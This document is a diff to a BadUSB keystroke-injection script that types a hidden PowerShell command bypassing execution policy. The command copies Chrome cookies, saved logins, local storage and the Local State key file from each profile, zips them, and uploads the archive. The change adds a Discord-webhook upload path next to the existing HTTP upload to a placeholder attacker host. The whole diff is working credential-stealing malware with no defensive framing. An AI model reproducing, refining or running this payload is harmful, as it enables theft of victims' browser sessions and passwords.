@@ -2,13 +2,24 @@ DEFAULTDELAY 20
 DELAY 1800
 GUI r
 DELAY 700
-STRING powershell -w hidden -nop -ep bypass -c "$o=$env:TEMP+'\s';if(Test-Path $o){rm $o -Recurse
-STRING  -Force};mkdir $o|Out-Null;$t="$env:LOCALAPPDATA\Google\Chrome\User Data";if(Test-Path
-STRING  $t){Get-ChildItem $t -Directory|Where Name -match 'Default|Profile'|%{foreach($f in
-STRING  @('Cookies','Login Data','Local Storage\leveldb\*.log','Local State')){Get-ChildItem
-STRING  (Join-Path $_.FullName $f) -EA 0|Select -First 5|%{try{Copy-Item $_.FullName
+STRING powershell -w hidden -nop -ep bypass -c
+STRING  "$sg=@{s='#SINK#';w='#WEBHOOK#';u='http://#IP#:#PORT#/up'};function UD($f){if(!(Test-Path
+STRING  $f)){return};if($sg.s -eq
+STRING  'discord'){$b='----bd'+[guid]::NewGuid().ToString('N');$e=[Text.Encoding]::GetEncoding('iso-88
+STRING 59-1');$n=[IO.Path]::GetFileName($f);$y=[IO.File]::ReadAllBytes($f);$h="--$b`r`nContent-Disposi
+STRING tion:
+STRING  form-data; name=`"files[0]`"; filename=`"$n`"`r`nContent-Type:
+STRING  application/octet-stream`r`n`r`n";$t="`r`n--$b--`r`n";$w=New-Object
+STRING  Net.WebClient;$w.Headers.Add('Content-Type',"multipart/form-data;
+STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBytes($t))|Out-Null}catc
+STRING h{}}else{try{(New-Object
+STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$o=$env:TEMP+'\s';if(Test-Path
+STRING  $o){rm $o -Recurse -Force};mkdir $o|Out-Null;$t="$env:LOCALAPPDATA\Google\Chrome\User
+STRING  Data";if(Test-Path $t){Get-ChildItem $t -Directory|Where Name -match
+STRING  'Default|Profile'|%{foreach($f in @('Cookies','Login Data','Local
+STRING  Storage\leveldb\*.log','Local State')){Get-ChildItem (Join-Path $_.FullName $f) -EA 0|Select
+STRING  -First 5|%{try{Copy-Item $_.FullName
 STRING  ($o+'\'+$_.BaseName+'_'+[guid]::NewGuid().ToString().Substring(0,4)) -Force -EA
-STRING  0}catch{}}}}}Compress-Archive -Path ($o+'\*') -DestinationPath ($env:TEMP+'\s.zip')
-STRING  -Force;$w=New-Object
-STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$env:TEMP+'\s.zip')|Out-Null"
+STRING  0}catch{}}}}}Compress-Archive -Path ($o+'\*') -DestinationPath ($env:TEMP+'\s.zip') -Force;UD
+STRING  $env:TEMP+'\s.zip'"
 ENTER
